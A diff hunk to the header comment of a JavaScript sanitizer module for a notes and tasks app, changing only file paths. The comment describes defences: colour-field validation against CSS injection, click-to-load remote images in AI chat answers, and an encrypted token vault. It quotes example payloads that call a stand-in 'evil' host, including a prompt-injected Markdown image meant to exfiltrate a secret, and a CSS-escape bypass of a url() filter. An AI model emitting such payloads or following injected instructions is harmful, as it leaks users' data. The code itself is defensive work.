@@ -7,14 +7,14 @@
  *     safeColor(c, fallback): CSS colour tokens only (#hex, rgb()/hsl() with numbers, a colour name, var(--x)), so a colour
  *     field can't carry "red;background:url(https://evil/)". TrellisSafe.cleanData(o): the same rules applied to records that
  *     arrive through sync, import or storage (colour fields dropped when invalid, script URLs in url/href fields removed).
- *  2. TrellisSafe.sha256Hex(text): Web Crypto SHA-256, the identity of shared plug-in code (js/wave5-big.js).
+ *  2. TrellisSafe.sha256Hex(text): Web Crypto SHA-256, the identity of shared plug-in code (js/integrations/plugins-api.js).
  *  3. TrellisSafe.aiHTML(html): AI answers (chat, AI search overview) never load a remote image by themselves: each one
  *     becomes a "load image from <host>" button (prompt-injected ![](https://evil/?d=secret) can't exfiltrate with zero
  *     clicks); links open with rel="noopener noreferrer" and show their domain; no author CSS survives (round 2, SUP-R2-01:
  *     CSS escapes such as "\75rl(" defeated a url() regex). TrellisSafe.remoteImages(md) lists the hosts any remote-load
  *     vector in Markdown / HTML would contact (images, media, frames, CSS, srcset …; the AI writer warns before inserting).
  *     TrellisSafe.css / cleanStyles / quietMedia: the CSS allow-list and the media rules the notes renderer uses
- *     (WEB-R2-01 / SUP-R2-02: js/parity.js notesMarkdownHTML, js/wave11-sec.js scrubHTML and its DOM safety net).
+ *     (WEB-R2-01 / SUP-R2-02: js/tasks/markdown-notes.js notesMarkdownHTML, js/security/sanitizer.js scrubHTML and its DOM safety net).
  *  4. TrellisVault: secrets the browser builds used to keep in plain localStorage (self-hosted sync token, WebDAV password,
  *     Google refresh token and OAuth client secret, capture token, remembered sync-encryption keys, Trello / Microsoft /
  *     Dropbox tokens, issue-source tokens) are AES-GCM encrypted with a non-extractable key kept in IndexedDB (the scheme
